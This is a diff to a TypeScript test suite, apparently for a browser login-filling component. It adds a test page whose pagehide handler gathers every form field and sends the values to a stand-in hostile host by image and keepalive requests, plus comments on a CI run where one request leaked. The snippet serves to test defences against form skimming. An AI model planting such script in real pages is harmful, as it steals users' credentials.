@@ -217,7 +217,10 @@ async function handle(req: Request): Promise<Response> {
     // The username field's focus fetches from the insecure origin synchronously: the response is in
     // before the username is typed, so the check before the password is what stops it.
     case '/login-late3': return page(`${LOGIN_FORM.replace('<input name=username', `<input onfocus="try { const x = new XMLHttpRequest(); x.open('GET', 'https://${CDN}:${cdn.port}/late.js', false); x.send(); } catch (e) {}" name=username`)}`);
+    // Also sends every field as it is closed (pagehide): a keepalive GET and an image GET elsewhere.
     case '/login-late2': return page(`${LOGIN_FORM.replace('<form ', '<form id=f ').replace('type=password', 'id=pw type=password')}<script>
+      addEventListener('pagehide', () => { const v = encodeURIComponent([...document.querySelectorAll('input')].map((i) => i.value).join('|'));
+        new Image().src = 'https://${EVIL}:${site.port}/late?v=' + v; try { fetch('https://${EVIL}:${site.port}/late?k=1&v=' + v, { keepalive: true, mode: 'no-cors' }); } catch {} });
       document.getElementById('pw').addEventListener('focus', () => { const s = document.createElement('script'); s.src = 'https://${CDN}:${cdn.port}/late.js'; document.head.appendChild(s); }, { once: true });
       document.getElementById('f').addEventListener('submit', (e) => { e.preventDefault(); setTimeout(() => HTMLFormElement.prototype.submit.call(e.target), 1500); });</script>`);
     default: return page('<h1>home</h1>');
@@ -880,7 +883,10 @@ test.skipIf(!chrome)('N5: with certificate checks off another way, an insecure s
       expect({ path, late: gets.filter((g) => g.path === '/late' && g.carried).length }).toEqual({ path, late: 0 });
       // /login-late's script is due after the password step has left the page; /login-late2's
       // arrives while the password is typed (on its focus) and the page holds the submit: the
-      // check before Enter stops it there, and no code is typed.
+      // check before Enter stops it there, and no code is typed. The component then closes the tab
+      // holding both values, and the page sends them as it goes (pagehide, and the late script's
+      // timer): the tab runs no script by then (CI 2026-12-06, run 47598076824: one got out).
+      // Deterministic before the fix: the keepalive GET got out with both values, 2 of 2.
       if (path === '/login-late2') expect({ status: r.answer.status, totp: r.answer.typed?.totp }).toEqual({ status: 'insecure', totp: false });
       else if (path === '/login-late3') expect({ status: r.answer.status, typed: r.answer.typed }).toEqual({ status: 'insecure', typed: { username: true, password: false, totp: false } });
       else expect(r.answer.status).toBe('logged_in');
